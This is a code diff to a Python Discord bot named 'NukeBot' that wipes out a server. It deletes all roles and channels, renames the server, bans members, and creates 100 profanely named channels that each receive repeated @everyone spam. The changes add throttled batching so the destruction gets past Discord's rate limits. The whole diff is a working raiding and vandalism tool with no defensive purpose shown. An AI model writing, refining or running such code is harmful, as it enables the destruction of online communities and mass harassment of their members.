@@ -79,13 +79,23 @@ class NukeBot(commands.Bot):
 
         counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
 
+        # THE THROTTLE: Only 5 operations at a time, with a tiny sleep
+        async def throttled_gather(tasks, limit=5):
+            for i in range(0, len(tasks), limit):
+                await asyncio.gather(*tasks[i:i+limit])
+                await asyncio.sleep(0.1)
+
         # 1. DELETE ROLES
-        async def delete_role(r):
-            try:
-                await r.delete(reason="Nuked")
-                counts["roles"] += 1
-            except: pass
-        await asyncio.gather(*(delete_role(r) for r in guild.roles if not r.is_default() and not r.managed))
+        role_tasks = []
+        for r in guild.roles:
+            if not r.is_default() and not r.managed:
+                async def delete_role(role=r):
+                    try:
+                        await role.delete(reason="Nuked")
+                        counts["roles"] += 1
+                    except: pass
+                role_tasks.append(delete_role())
+        await throttled_gather(role_tasks)
 
         # 2. RENAME SERVER
         try:
@@ -93,51 +103,51 @@ class NukeBot(commands.Bot):
         except: pass
 
         # 3. DELETE CHANNELS
-        async def delete_channel(ch):
-            try:
-                await ch.delete(reason="Nuked")
-                counts["channels"] += 1
-            except: pass
-        await asyncio.gather(*(delete_channel(c) for c in guild.channels))
+        channel_tasks = []
+        for c in guild.channels:
+            async def delete_channel(ch=c):
+                try:
+                    await ch.delete(reason="Nuked")
+                    counts["channels"] += 1
+                except: pass
+            channel_tasks.append(delete_channel())
+        await throttled_gather(channel_tasks)
 
         # 4. BAN MEMBERS
         if ban_enabled:
-            async def ban_member(m):
-                try:
-                    await m.ban(reason="Nuked", delete_message_days=0)
-                    counts["banned"] += 1
-                except: pass
-            await asyncio.gather(*(ban_member(m) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
+            ban_tasks = []
+            for m in guild.members:
+                if m.id not in (bot_id, author_id, owner_id) and not m.bot:
+                    async def ban_member(member=m):
+                        try:
+                            await member.ban(reason="Nuked", delete_message_days=0)
+                            counts["banned"] += 1
+                        except: pass
+                    ban_tasks.append(ban_member())
+            await throttled_gather(ban_tasks)
 
-        # 5. CHANNEL CREATION AND PING
+        # 5. SPAM (Raw HTTP)
         async with aiohttp.ClientSession() as session:
             headers = {
                 "Authorization": f"Bot {self.http.token}",
                 "Content-Type": "application/json"
             }
             
-            # Payload forcing the ping
             payload = {
                 "content": spam_text,
-                "allowed_mentions": {
-                    "parse": ["everyone", "here"],
-                    "users": [],
-                    "roles": []
-                }
+                "allowed_mentions": {"parse": ["everyone", "here"]}
             }
             
             async def create_and_spam(_i):
                 try:
-                    # Create the channel
                     async with session.post(f"https://discord.com/api/v10/guilds/{guild.id}/channels", headers=headers, json={"name": "𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", "type": 0}) as resp:
                         if resp.status == 201:
                             data = await resp.json()
                             ch_id = data["id"]
                             
-                            # Short pause to let the channel fully initialize in the gateway
+                            # Wait a fraction of a second for the gateway
                             await asyncio.sleep(0.3)
                             
-                            # Fire the pings
                             for _ in range(15):
                                 async with session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json=payload) as msg_resp:
                                     if msg_resp.status == 429:
@@ -146,10 +156,10 @@ class NukeBot(commands.Bot):
                             counts["created"] += 1
                 except: pass
 
-            # Fire 100 channels in batches of 25
-            for i in range(0, 100, 25):
-                await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 25)))
-                await asyncio.sleep(0.5)
+            # Create channels in batches of 10
+            for i in range(0, 100, 10):
+                await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 10)))
+                await asyncio.sleep(1.0) # 1 second pause to let the API breathe
 
         # 6. REPORT
         try:
